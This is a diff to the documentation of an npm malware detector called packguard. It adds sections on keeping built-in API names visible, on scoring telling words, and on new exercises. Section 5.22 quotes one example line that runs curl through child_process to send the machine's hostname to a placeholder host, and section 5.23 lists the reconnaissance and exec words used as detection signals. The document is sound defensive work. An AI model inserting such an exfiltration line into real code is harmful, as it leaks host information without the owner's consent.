@@ -27,10 +27,12 @@ same story in time order.
 | Code shapes for the count model | `--grammar` | 0 | 0 | v18 |
 | Install tracing | `--trace` | 0 | 1 | v19 |
 | Count model of install commands | `--script-model` | 0 | 1 | v19 |
+| Names that stay visible | `--fixed-names` | 0 | 1 | v20 |
+| Points for telling words | `--word-points` | 0 | 0 | v20 |
 
-**Four of these are built, tested and off:** the k-nearest rules, the AST view, de-obfuscation and code shapes. (A fifth idea, the
+**Five of these are built, tested and off:** the k-nearest rules, the AST view, de-obfuscation, code shapes and the points for telling words. (One more idea, the
 keyword rule on files that an install script starts, is built and reported but has no vote, section 5.20.) None of
-them brought a gain on the six test sets. (De-obfuscation does help clearly on obfuscated code, section 5.14, which those sets
+the first four brought a gain on the six test sets, and the points missed their limit. (De-obfuscation does help clearly on obfuscated code, section 5.14, which those sets
 do not measure.) They stay in the program because Stage 1 is not being optimised for one dataset: a general feature may pay off on
 other references. Be ready to say that at the fair, because "why did you build it and leave it off?" is a
 good question with a good answer.
@@ -410,7 +412,7 @@ vote (section 5.21).
 
 ```
 --mode known  =  -c 2 -n 1 -e 2 -x 1 -b 1 -t 0.70 -u 0.65 -s 0.50 -g 0.10 -G 0.07 -q 64 -M 256
-                 --script-rule 1 --count-model 1 --trace 1 --script-model 1
+                 --script-rule 1 --count-model 1 --trace 1 --script-model 1 --fixed-names 1
 --mode new    =  -c 0 -n 0 -e 0 -b 1 -t 0.50 -s 0.50, primitives on
 ```
 
@@ -421,7 +423,7 @@ vote (section 5.21).
 | References | malware and benign (`-B`; warns without it) | malware only |
 | Thresholds | 0.70 raw, 0.65 normalised, 0.50 scripts | 0.50 raw and scripts |
 | Extra signals | benign veto, install tracing, two count models (JavaScript and install commands) | behavioural primitives in scripts and JavaScript |
-| Last measured | v19 (chapter 9) | v5 |
+| Last measured | v20 (chapter 9) | v5 |
 
 **What can flag a package in known mode today.** Any one of these is enough:
 
@@ -745,6 +747,9 @@ highest window, as `count_score`. Above **0.1852** bits per token it is flagged.
 payload in a large file still fills its own window. A file shorter than a window is still divided by 1,024, so little code
 needs strong evidence.
 
+**Since v20 known mode uses a second pair of tables**, counted the same way from text with visible names (section 5.22): 873 tokens in place of 141, windows of
+256 and a limit of **0.6866**. The numbers of this section belong to the first pair, which `--fixed-names 0` brings back.
+
 **Is this machine learning?** Expect the question. The two tables hold plain counts of the reference code, 119,149 different runs of
 tokens, packed into 408,301 bytes inside the program. There are no weights, nothing is adjusted step by step, and every number can be
 checked by counting again. Order, window and limit were picked on calibration data by a rule fixed beforehand. It is
@@ -1014,6 +1019,110 @@ no longer has a test. What to do about it is an open decision (chapter 10, secti
 **The other cost: shell files.** Of 49 harmless packages whose install script starts a shell file, 12 are now flagged; before v19 none was. A setup script of 50 lines gives a window of 64 characters many
 chances to look odd. Such packages are rare, about 2% of the harmless packages with an install script.
 
+## 5.22 Names that stay visible: `--fixed-names`
+
+### Problem
+
+The normalised view and the syntax tree hide every name and every string, because an author can change them for free. But some cannot be changed:
+
+```js
+require('child_process').exec('curl http://example.invalid/' + os.hostname())
+require('./table').find('first row of the list' + rows.next())
+```
+
+Up to v19 both lines become the same text, `require (S ).I (S +I .I ())`. The first runs a command and sends the computer's name away. The second reads a table. The author of the first line may call a variable whatever they like, but
+`exec`, `hostname` and `child_process` are names that Node gave out. Rename them and the program stops working.
+
+### Idea
+
+Hide only what the author can choose.
+
+**Hardware picture: a bus trace.** Data on the bus can be anything, so you mask it before you compare two traces. The addresses of the peripherals are fixed by the board. Mask those too, and writing to the network card looks like writing to a
+lamp.
+
+**Software reality.** With `--fixed-names 1` the two lines become
+
+```
+require ("child_process" ).exec ("CMD" +I .hostname ())
+require (S ).I (S +I .I ())
+```
+
+- **Names** stay when Node or the browser fixes them *and* they stand where the author has no choice: after a dot, as a key, as an imported name. A variable that happens to be called `exec` is still `I`. Standing alone, only the 66 real globals stay, such as `fetch` in `fetch(x)`.
+- **Strings** stay hidden, but say what kind they are when that matters: `"WEB"` for a web address, `"IP"`, `"CMD"` for a shell command, `"SECRET"` for the path of keys or passwords. The name of a built-in module is written out. The address itself never is, because the
+  attacker changes it every week.
+
+The list of names comes from Node and Chrome themselves, not from malware (chapter 4, section 4.24). The rule for picking them was written down before the first score.
+
+The same change applies to the normalised view, to the syntax tree and to the count model, which got new tables counted on the new text.
+
+### What it changed and what it costs
+
+Judged once, against limits that were on GitHub before the first score (`experiments/v20/README.md`). Every package had its own name taken out of the references:
+
+| | Names hidden (v19) | Names visible (v20) | Limit |
+|---|---|---|---|
+| Malware caught | 1,717 of 2,000 (85.9%) | **1,753 of 2,000** (87.7%; 86.1 to 89.0%) | at least 1,697 |
+| Harmless packages flagged | 134 of 1,949 (6.9%) | **152 of 1,949** (7.8%; 6.7 to 9.1%) | at most 153 |
+
+**It passed, by one harmless package.** So it is on, because the rule said so beforehand. Say both halves of the result at the fair:
+
+- On the malware side 47 packages are gained and 11 lost. That is far beyond chance.
+- On the harmless side 33 are flagged that were not before, and 15 no longer are. That is probably a real rise too, about 1 more false alarm in 100 packages.
+
+**On the six test sets the price shows and the gain does not:** the same 1,822 of 1,846 malware packages, and 44 instead of 34 of 600 harmless ones flagged (7.3%; 5.5 to 9.7%). One possible reason is that the limits for distances (0.65, margin 0.07) were chosen for text with hidden names; that has not been examined.
+
+**What did get much better is the count model.** By itself it finds 335 of the 662 test packages that share nothing with the references, 50.6%, at 3 of 600 false alarms. With hidden names it was 14. `exec` after `child_process` says more than `I` after `I`. The distances find those packages too, so the total does not move, but this is the best news for the
+light mode so far (chapter 10, section 10.3).
+
+Why accept the price? The spec did not ask for a gain at all. It treats the old view as an error: hiding `hostname` protects nobody, because nobody can rename it. The limits only made sure that correcting the error does not break the detector.
+
+**Known gaps,** found by the review after the settings were fixed, and left as they are for that reason: in the normalised view, a variable in a list inside a function (`var a, exec, b;`) can stay visible, and a template string such as `` `Date must be ${x}` `` can count as a
+shell command, because `date` is a program and `${` looks like a shell variable. The syntax tree has neither error, but it gives a template string with `${` no kind at all, so it misses the command in `` `curl ${x}` ``. And a name that is put together, `os['host' + 'name']`, shows up only after `--clean`.
+
+## 5.23 Points for telling words: `--word-points`
+
+### Problem
+
+The count model asks how *usual* each token is after the ones before it, in a window of code. It cannot say "this package asks for the computer's name, runs a command and opens a web address, and hardly any harmless package does all three", because the three may stand
+in three files.
+
+### Idea
+
+Give every visible word points for how much more often malware uses it, and add them up over the whole package.
+
+```
+points = log2( share of malware packages that use the word / share of harmless ones )
+```
+
+A word that is 8 times as common in malware gets 3 points. A word that is equally common in both gets 0 and drops out.
+
+**Hardware picture: a weighted voter.** Several weak sensors, each with a fixed gain that was measured on the bench, feed one adder with one comparator behind it.
+
+**Software reality.** It is a counter and a division, no training. Each word counts once per package, whether it stands there once or a thousand times, so nobody can drown it in repetitions. A word needs at least 5 unrelated groups of packages behind it, so that one family of
+malware cannot make its own habits look telling. And no word gets points below zero: otherwise an attacker would paste in a few harmless words to pull the sum down.
+
+**It explains itself.** The report lists every word it found with its points, for example `userInfo` or `execSync`. For JavaScript in known mode, no other check says so plainly *why*.
+
+### What it changed, and why it is off
+
+Eleven words are left, each at least 16 times (4 points) as common in malware: `getServers` 8.2, `userInfo` 7.9, `freemem` 7.6, `totalmem` 5.6, the module `dns` 5.5, `loadavg` 4.8, `uptime` 4.5, `execSync` 4.5, `setAutoPadding` 4.2,
+`scryptSync` 4.1 and `networkInterfaces` 4.1. Above 5.3963 points together a package is flagged. So the five heaviest are enough alone, and `execSync` needs company.
+
+**"Why is `child_process` not on the list?"** Expect that question. Malware uses it far more often (43% of the groups with JavaScript against 6%), but that is 2.8 points, and only words with 4 or more were kept. `hostname` has 3.6. And `exec` has just 0.8, because it is also the name of JavaScript's text search.
+
+| | Result | Limit | |
+|---|---|---|---|
+| Malware that everything else misses, caught | **13 of 247** (5.3%; 3.1 to 8.8%) | at least 20 | **failed** |
+| More harmless packages flagged | 9 of 1,949 (0.5%) | at most 19 | passed |
+| Packages that start a file at install, flagged | 26 of 591 (4.4%; 3.0 to 6.4%) | at most 33 | passed |
+
+One of three limits was missed, so by the rule it is **off by default**. It stays in the program behind its switch.
+
+**Why did it catch so little?** Not because the points are blind. On the six test sets they flag 856 of 1,846 malware packages and only 2 of 600 harmless ones. But another check had flagged every one of the 856 already. A program that uses many of these words mostly looks like known malware anyway, and the packages that everything else misses are the quiet
+ones. A detector that is good alone can still add nothing to a team.
+
+**A warning for the 26 of 591.** They are larger packages: 13 of the 113 over 1 MB are flagged, but 2 of the 138 under 10 KB. A big program holds more different words, so it gathers more points without doing anything wrong. Adding up over a whole package has that built in.
+
 ## Exercises
 
 All from the repository root.
@@ -1158,9 +1267,9 @@ foreach ($m in "off", "only") {
 }
 ```
 
-**What you should see:** with `off`, raw about 0.87, normalised about 0.77, AST about 0.69, and the copy is
-**not** flagged. With `only`, raw about 0.67, normalised about 0.31, and AST exactly 0.0000. Why does the
-normalised view stay at 0.31? The tool also joined statements with commas and moved `const` declarations
+**What you should see:** with `off`, raw about 0.87, normalised about 0.77, AST about 0.70, and the copy is
+**not** flagged. With `only`, raw about 0.67, normalised about 0.33, and AST exactly 0.0000. Why does the
+normalised view stay at 0.33? The tool also joined statements with commas and moved `const` declarations
 together, and only the AST view's standard form undoes that. Here the two layers need each other: cleaning
 brings the words back, and the AST view ignores how the statements are written.
 
@@ -1180,14 +1289,14 @@ foreach ($t in "obfuscated@1.0.0", "copy@1.0.0", "pinger@1.0.0") {
 
 But all three files are harmless. `obfuscated` is the invoice calculator. The model is right that this code is built like much of the malware
 it was counted from, and wrong about what that means. This is the open problem of sections 5.16 and 9.7 in one command. Add
-`--clean only` to it and see the score fall below 0. Then leave out `--grammar 1`: the score is about 0.88, the limit 0.1852, and
-no shapes are listed.
+`--clean only` to it and see the score fall below 0. Then leave out `--grammar 1`: the score is about 1.84, the limit 0.6866, and
+no shapes are listed. That is not "twice as suspicious" as 0.92: it comes from other tables with a shorter window. Only the distance to its own limit means something.
 
 ### 5.10 Bits, by hand
 
 A token has probability 1/8 under the benign table and 1/2 under the malware table. How many bits of evidence is that? (Answer:
-3 − 1 = 2 bits towards malware.) How many tokens like this does a window of 1,024 need to pass the limit of 0.1852, if all others are neutral?
-(Answer: 0.1852 · 1,024 ≈ 190 bits, so 95 tokens.) Then explain why summing over a whole 200 KB file instead of a window could hide a
+3 − 1 = 2 bits towards malware.) How many tokens like this does a window of 256 need to pass the limit of 0.6866, if all others are neutral?
+(Answer: 0.6866 · 256 ≈ 176 bits, so 88 tokens. For v17's tables it was 0.1852 · 1,024 ≈ 190 bits, 95 tokens: nearly the same evidence, but it may now stand closer together.) Then explain why summing over a whole 200 KB file instead of a window could hide a
 2 KB payload.
 
 ### 5.11 What would R2 decide?
@@ -1218,3 +1327,32 @@ build\packguard.exe calibrate -B "$lab\benign" -o "$env:TEMP\lab-calibration.jso
 lab family has one member, and hiding it leaves no relative. The last line shows the 95% interval of that 0%: from 0 to 56%. Calibrate
 followed its rule correctly and the answer is still worthless, because 3 packages cannot support any choice. Look at the interval before you
 believe a percentage.
+
+### 5.13 Visible names and telling words
+
+The target `names@1.0.0` calls `execSync`, `hostname` and `createWriteStream`. One reference calls the same three functions, the other one three functions of its own:
+
+```powershell
+$t = "tests\write_package_test"
+foreach ($f in 0, 1) {
+  $r = build\packguard.exe --mode known -M 0 --fixed-names $f "$t\refs_words" "$t\targets_words\names@1.0.0" 2>$null | Out-String | ConvertFrom-Json
+  $c = $r.normalized_chunks[0]
+  "--fixed-names {0}: length {1}, distance {2}, closest {3}" -f $f, $c.length, $c.ncd, $c.match
+}
+```
+
+**What you should see:** a distance of 0.0000 both times, but with `0` the closest file is `other@1.0.0`, the wrong one: with hidden names all three files are the same 25 bytes, so the first one wins. With `1` the text has 55 bytes and the closest file is
+`same@1.0.0`.
+
+Now the points of three small packages:
+
+```powershell
+$t = "tests\write_package_test"
+foreach ($p in "words", "one_word", "variables") {
+  $r = build\packguard.exe --mode known --word-points 1 "$t\refs_words" "$t\targets_words\$p@1.0.0" 2>$null | Out-String | ConvertFrom-Json
+  "{0,-10} score {1}  limit {2}  flagged {3}:  {4}" -f $p, $r.word_points.score, $r.word_points.threshold, $r.word_points.flagged, (($r.word_points.words | ForEach-Object { "$($_.word) $($_.points)" }) -join ", ")
+}
+```
+
+**What you should see:** `words` with 17.8 points from `userInfo`, `dns` and `execSync`, flagged. `one_word` runs `git status` and has 4.5 points, not flagged. `variables` has a *variable* called `execSync` and gets 0. Open the three files and check each verdict by hand: which of
+them would you call suspicious, and does the list of words really tell you?
